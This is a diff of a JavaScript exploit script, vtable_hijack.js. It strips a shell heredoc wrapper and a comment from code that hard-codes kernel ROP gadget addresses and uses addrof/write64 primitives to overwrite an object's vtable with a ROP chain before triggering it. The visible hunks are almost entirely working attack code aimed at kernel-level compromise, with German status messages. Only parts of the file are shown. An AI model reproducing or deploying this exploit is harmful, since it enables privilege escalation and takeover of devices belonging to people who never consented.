@@ -1,4 +1,3 @@
-cat << 'EOF' > vtable_hijack.js
 (function(global) {
     'use strict';
     const GADGETS = { pop_rax: 0xffffffff80498da9n, pop_rbx: 0xffffffff80465641n, mov_rbx_rax: 0xffffffff8048703fn, swapgs_sysretq: 0xffffffff8045fd14n, sysent_target: 0xffffffff81093780n };
@@ -17,7 +16,7 @@ cat << 'EOF' > vtable_hijack.js
                 const ropArray = new Uint32Array(ropBuf.length); ropArray.set(ropBuf);
                 const ropArrayAddr = this.tc.addrof(ropArray);
                 const victimAddr = this.tc.addrof(victimObj);
-                const targetWriteAddr = victimAddr + 0n; // VTable offset
+                const targetWriteAddr = victimAddr + 0n;
                 this.tc.write64(targetWriteAddr, ropArrayAddr);
                 console.log("[!] VTable umgebogen. Triggere...");
                 victimObj.save(); 
@@ -26,4 +25,3 @@ cat << 'EOF' > vtable_hijack.js
     }
     global.VTableHijacker = VTableHijacker;
 })(typeof window !== 'undefined' ? window : globalThis);
-EOF
